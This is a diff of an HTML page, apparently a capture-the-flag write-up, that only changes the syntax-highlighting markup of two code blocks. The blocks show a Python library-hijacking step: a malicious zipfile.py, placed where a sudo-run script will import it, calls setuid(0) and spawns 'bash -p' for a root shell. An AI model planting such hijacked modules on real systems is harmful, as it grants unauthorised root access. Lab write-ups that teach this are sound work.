@@ -203,11 +203,11 @@ PORT   STATE SERVICE REASON  VERSION
 a module before it checks <code>/usr/lib</code> directory for python scripts.We can abuse one of the modules by creating a malicious script in the current working directory.A module <code>zipfile</code> will have
 script <code>zipfile.py</code>.</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">#!/usr/bin/env python</span><br><span class="line">import os</span><br><span class="line">import zipfile</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><code class="hljs python3">#!/usr/bin/env python<br>import os<br>import zipfile<br></code></pre></td></tr></table></figure>
 <ul>
 <li>I created a <code>zipfile.py</code> in the directory and added this piece of code below.</li>
 </ul>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">import os</span><br><span class="line">os.setuid(0);os.setgid(0);os.system(&quot;bash -p&quot;)</span><br></pre></td></tr></table></figure>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><code class="hljs python3">import os<br>os.setuid(0);os.setgid(0);os.system(&quot;bash -p&quot;)<br></code></pre></td></tr></table></figure>
 <ul>
 <li>I ran the <code>sudoers rule </code> command again to gain root</li>
 </ul>
